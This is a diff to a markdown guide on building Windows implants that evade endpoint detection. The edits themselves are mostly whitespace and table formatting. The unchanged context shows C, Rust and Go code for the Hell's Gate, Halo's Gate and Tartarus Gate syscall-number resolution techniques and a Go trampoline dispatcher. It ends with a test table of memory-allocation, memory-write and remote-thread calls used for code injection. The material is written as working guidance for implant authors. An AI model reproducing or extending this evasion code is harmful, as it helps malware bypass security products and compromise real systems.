@@ -360,6 +360,7 @@ func (r *RecycledGate) Dispatch(hash uint64, args ...uintptr) uint32 {
 ```
 
 **Go-specific caveats**:
+
 - `NOSPLIT` budget is ~768 bytes of trampoline stack use. `sub sp, 0xB8` = 0xB8 = 184 bytes — fine.
 - Do not call any non-`NOSPLIT` function from the trampoline. That includes `panic`, `print`, anything from the `runtime` package.
 - The race detector (`-race`) will see unknown memory writes and complain about the ntdll read. Build implants with race detector off.
@@ -384,7 +385,7 @@ All three languages follow the same logic:
 6. Return (TABLE, gadget)
 ```
 
-The filter is always "starts with Zw", not "Nt", to avoid duplicate entries (every syscall has both a Zw* and Nt* export pointing to the same stub).
+The filter is always "starts with Zw", not "Nt", to avoid duplicate entries (every syscall has both a Zw*and Nt* export pointing to the same stub).
 
 ---
 
@@ -399,6 +400,7 @@ All three languages share the same gate logic; the code diverges only on syntax.
 Reads the SSN from the 32-bit immediate at `stub + 4`. Works only on unhooked stubs.
 
 **C**:
+
 ```c
 // returns SSN or 0xFFFFFFFF on failure (stub hooked)
 uint32_t hells_gate(void *stub_addr) {
@@ -410,6 +412,7 @@ uint32_t hells_gate(void *stub_addr) {
 ```
 
 **Rust**:
+
 ```rust
 pub unsafe fn hells_gate(stub: *const u8) -> Option<u32> {
     let prologue = core::ptr::read_unaligned(stub as *const u32);
@@ -419,6 +422,7 @@ pub unsafe fn hells_gate(stub: *const u8) -> Option<u32> {
 ```
 
 **Go**:
+
 ```go
 func hellsGate(stub uintptr) (uint32, bool) {
     prologue := *(*uint32)(unsafe.Pointer(stub))
@@ -432,6 +436,7 @@ func hellsGate(stub uintptr) (uint32, bool) {
 When the direct stub is hooked, walk stubs at ±N × 0x20 offsets until an unhooked neighbor is found. SSN is derived from the neighbor's SSN by subtracting/adding the walk distance.
 
 **C**:
+
 ```c
 uint32_t halos_gate(void *stub_addr, int max_walk) {
     uint8_t *base = (uint8_t *)stub_addr;
@@ -454,6 +459,7 @@ uint32_t halos_gate(void *stub_addr, int max_walk) {
 ```
 
 **Rust**:
+
 ```rust
 pub unsafe fn halos_gate(stub: *const u8, max_walk: isize) -> Option<u32> {
     for delta in 1..=max_walk {
@@ -473,6 +479,7 @@ pub unsafe fn halos_gate(stub: *const u8, max_walk: isize) -> Option<u32> {
 ```
 
 **Go**:
+
 ```go
 func halosGate(stub uintptr, maxWalk int) (uint32, bool) {
     for delta := 1; delta <= maxWalk; delta++ {
@@ -498,6 +505,7 @@ func halosGate(stub uintptr, maxWalk int) (uint32, bool) {
 Extends Halo's by accepting additional hook prologues. Recognizes `E9 rel32` (JMP), `FF 25 rel32` (indirect JMP), and preserves the neighbor-walk fallback. Most EDRs that defeat Halo's also defeat Tartarus — treat as legacy.
 
 **C** (only the pattern-extension; wire the rest like Halo's):
+
 ```c
 static int is_clean_or_resolvable(uint8_t *p, uint32_t *ssn_out) {
     // Clean Hell's prologue
@@ -590,7 +598,7 @@ Pragmatic approach: generate fixed-size variants `reCycall4`, `reCycall6`, `reCy
 **Validation panel** (run after any dispatcher change):
 
 | API | Args | Purpose |
-|---|---|---|
+| --- | --- | --- |
 | `NtAllocateVirtualMemory` | 6 | Tests 5th arg (`AllocationType`) and 6th arg (`Protect`) |
 | `NtWriteVirtualMemory` | 5 | Tests full 5-arg path (return-by-buffer) |
 | `NtCreateThreadEx` | 11 | Tests 11-arg variant (stress test) |
